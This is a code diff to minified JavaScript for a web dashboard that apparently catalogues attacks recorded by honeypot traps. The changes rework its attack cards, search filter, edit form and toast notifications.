-    el('div',{className:'n'},el('b',{},String(s.ipCount)),` ${s.ipCount===1?'IP':'IPs'}, last seen ${when(s.last,false)}`,el('br'),Object.keys(s.traps).map(trap).join(', '),s.variants?`, ${plural(s.variants,'variant','variants')}`:''),
-    el('p',{className:'nt'},vis(s.note)||'No notes yet.'),
-    el('div',{className:'act'},web&&el('a',{href:s.source,target:'_blank',rel:'noopener noreferrer'},'Source'),
-      el('button',{type:'button',className:'sm','aria-label':`Edit ${vis(s.name)}`,onclick:()=>editCard(s,box)},'Edit')));
+  $('findBox').hidden=D.strains.length<FEW&&!q;
+  const list=[...D.strains].sort((a,b)=>a.last<b.last?1:-1).filter(s=>!q||[s.name,s.note,s.source,...s.ips,...s.hosts.map(h=>h.host),...Object.keys(s.traps).map(trap),...s.seq.flatMap(x=>[T[x]?.name,T[x]?.mitre])].join('\n').toLowerCase().includes(q));
+  if(!list.length&&!edit)$('cat').replaceChildren(el('p',{className:'note'},q?'No attack matches.':'None yet. Press "Name it" on an attack to be told when it comes back.'));
+  else keep($('cat'),list.map(s=>[s.id,edit===s.id?'edit':JSON.stringify([s.name,s.note,s.source,s.last,s.seen,s.ipCount,s.variants,s.traps,s.hosts,s.decoded,open.has(s.id),new Date().toDateString()]),s]),s=>edit===s.id?editCard(s):strainCard(s))};
+const strainCard=s=>{
+  const shown=open.has(s.id),box=el('article',{className:'case'+(shown?' open':'')});box.dataset.id=s.id;
+  const web=/^https?:\/\//i.test(s.source),rows=[['Came back',s.seen?`${plural(s.seen,'time','times')}, ${plural(s.ipCount,'address','addresses')} in all`:'Not yet'],['Seen on',Object.keys(s.traps).map(trap).join(', ')]];
+  if(s.hosts.length)rows.push(['Fetches from',hosts(s.hosts)]);
+  box.append(el('div',{className:'top'},el('b',{},vis(s.name)),el('span',{},when(s.last,false))),bars(s.seq),el('h3',{},s.say),
+    el('dl',{className:'facts'},rows.flatMap(([k,v])=>[el('dt',{},k),el('dd',{},v)])),s.note&&el('p',{className:'nt'},vis(s.note)),
+    el('div',{className:'act'},btn('open',shown?'Hide the commands':'Show the commands',()=>{shown?open.delete(s.id):open.add(s.id);again(s.id);focusOn(s.id,'open')},{'aria-expanded':String(shown)}),
+      btn('edit','Edit',()=>{if(edit){$('e_name')?.focus();return}edit=s.id;again(s.id);$('e_name').focus()},{'aria-label':`Edit ${vis(s.name)}`}),web&&el('a',{href:s.source,target:'_blank',rel:'noopener noreferrer'},'Source')));
+  if(shown)box.append(el('div',{className:'more'},steps(s)));
   return box};
-const editCard=(s,box)=>{
-  if(edit){document.querySelector('.st input')?.focus();return}
-  edit=s.id;
-  const v={},field=(label,key,tag,max)=>{const id='e_'+key,e=el(tag,{id,maxLength:max,autocomplete:'off'});e.value=s[key];v[key]=e;return el('div',{className:'notes'},el('label',{htmlFor:id},label),e)};
+const editCard=s=>{
+  const box=el('article',{className:'case'}),v={},field=(label,key,tag,max)=>{const id='e_'+key,e=el(tag,{id,maxLength:max,autocomplete:'off'});e.value=s[key];v[key]=e;return el('div',{className:'field'},el('label',{htmlFor:id},label),e)};
+  box.dataset.id=s.id;
   const hint=el('span',{className:'small',role:'status'}),save=el('button',{type:'button',className:'pri'},'Save');
-  const close=()=>{edit='';drawCat();document.querySelector(`[data-s="${s.id}"] button`)?.focus()};
+  const close=()=>{edit='';again(s.id);focusOn(s.id,'edit')};
   save.onclick=async()=>{
     save.disabled=true;
     const r=await post('api/lab/strain',{id:s.id,name:v.name.value,note:v.note.value,source:v.source.value});
     save.disabled=false;
     if(r.error){hint.textContent=r.error;return}
-    Object.assign(s,{name:v.name.value.trim(),note:v.note.value.trim(),source:v.source.value.trim()});close();load()};
-  box.replaceChildren(field('Name','name','input',60),field('Notes','note','textarea',4000),field('Source','source','input',500),
+    Object.assign(D.strains.find(x=>x.id===s.id)||s,{name:v.name.value.trim(),note:v.note.value.trim(),source:v.source.value.trim()});close();load()};
+  box.append(field('Name','name','input',60),field('Notes','note','textarea',4000),field('Source, if you found it written up elsewhere','source','input',500),
     el('div',{className:'act'},save,el('button',{type:'button',onclick:close},'Cancel'),hint));
-  v.name.focus()};
-$('find').oninput=()=>{if(D&&!edit)drawCat()};
+  return box};
+$('find').oninput=()=>{if(D)drawCat()};
 
-let tm;const toast=(title,text)=>{$('toast').replaceChildren(el('b',{},vis(title)),el('span',{},vis(text)));$('toast').hidden=false;clearTimeout(tm);tm=setTimeout(()=>$('toast').hidden=true,5000)};
-$('leg').append(...PHASES.map(([,n,c])=>{const i=el('i');i.style.color=i.style.background=`var(${c})`;return el('span',{},i,n)}));
-$('aut').append(el('p',{className:'note'},'Pick a find to open it.'));
+let tm;const toast=(title,text,back)=>{$('toast').replaceChildren(el('div',{},el('b',{},title),el('span',{},text)),...(back?[el('button',{type:'button',className:'sm',onclick:()=>{$('toast').hidden=true;back()}},'Undo')]:[]));$('toast').hidden=false;clearTimeout(tm);tm=setTimeout(()=>$('toast').hidden=true,back?12000:5000)};
 load();
 let soon;const es=new EventSource('api/events');
 es.addEventListener('lab',()=>{clearTimeout(soon);soon=setTimeout(load,400)});
-es.addEventListener('toast',m=>{const t=JSON.parse(m.data);if(t.kind==='lab')toast(t.title,t.text+(t.xp?`. +${t.xp} XP`:''))});
+es.addEventListener('toast',m=>{const t=JSON.parse(m.data);if(t.kind==='lab')toast(vis(t.title),vis(t.text))});
 </script>
 </body>
 </html>
